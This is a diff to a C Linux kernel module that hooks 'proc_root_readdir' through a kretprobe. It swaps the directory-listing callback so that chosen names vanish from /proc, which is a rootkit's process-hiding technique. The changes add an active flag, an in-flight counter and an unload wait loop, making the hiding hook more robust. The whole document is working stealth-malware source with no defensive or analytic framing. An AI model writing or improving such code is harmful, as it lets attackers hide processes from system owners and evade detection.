@@ -11,6 +11,8 @@
 #include <linux/kprobes.h>
 #include <linux/rcupdate.h>
 #include <linux/xarray.h>
+#include <linux/atomic.h>
+#include <linux/delay.h>
 #include <linux/version.h>
 
 #include "hk.h"
@@ -27,6 +29,8 @@ struct hd_ctx_entry {
 
 static DEFINE_SPINLOCK(hd_lock);
 static DEFINE_XARRAY_FLAGS(hd_actors, XA_FLAGS_LOCK_IRQ);
+static bool hd_active;
+static atomic_t hd_inflight = ATOMIC_INIT(0);
 static char hd_names[HD_MAX][HD_NAME_MAX];
 static int hd_count;
 
@@ -81,6 +85,8 @@ static int hd_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
 	unsigned long flags;
 	void *prev;
 
+	if (!READ_ONCE(hd_active))
+		return 1;
 	if (!ctx || !ctx->actor || ctx->actor == hd_filldir ||
 	    ((unsigned long)ctx->actor & 3UL))
 		return 1;
@@ -96,6 +102,7 @@ static int hd_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
 	e->ctx = ctx;
 	e->orig_actor = orig_actor;
 	ctx->actor = hd_filldir;
+	atomic_inc(&hd_inflight);
 	return 0;
 }
 
@@ -109,6 +116,7 @@ static int hd_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 	__xa_erase(&hd_actors, (unsigned long)e->ctx);
 	xa_unlock_irqrestore(&hd_actors, flags);
 	e->ctx->actor = e->orig_actor;
+	atomic_dec(&hd_inflight);
 	return 0;
 }
 
@@ -120,7 +128,8 @@ int hidedir_init(void)
 void hidedir_exit(void)
 {
 	hidedir_stop();
-	xa_destroy(&hd_actors);
+	if (atomic_read(&hd_inflight) == 0)
+		xa_destroy(&hd_actors);
 }
 
 int hidedir_add(const char *name)
@@ -184,11 +193,22 @@ void hidedir_clear(void)
 
 int hidedir_start(void)
 {
-	return hk_kretprobe_install_ex(&hd_krp, "proc_root_readdir", hd_entry,
-				       hd_ret, sizeof(struct hd_ctx_entry));
+	int ret;
+
+	WRITE_ONCE(hd_active, true);
+	ret = hk_kretprobe_install_ex(&hd_krp, "proc_root_readdir", hd_entry,
+				     hd_ret, sizeof(struct hd_ctx_entry));
+	if (ret)
+		WRITE_ONCE(hd_active, false);
+	return ret;
 }
 
 void hidedir_stop(void)
 {
+	int i;
+
+	WRITE_ONCE(hd_active, false);
+	for (i = 0; i < 200 && atomic_read(&hd_inflight) > 0; i++)
+		msleep(5);
 	hk_kretprobe_remove(&hd_krp);
 }
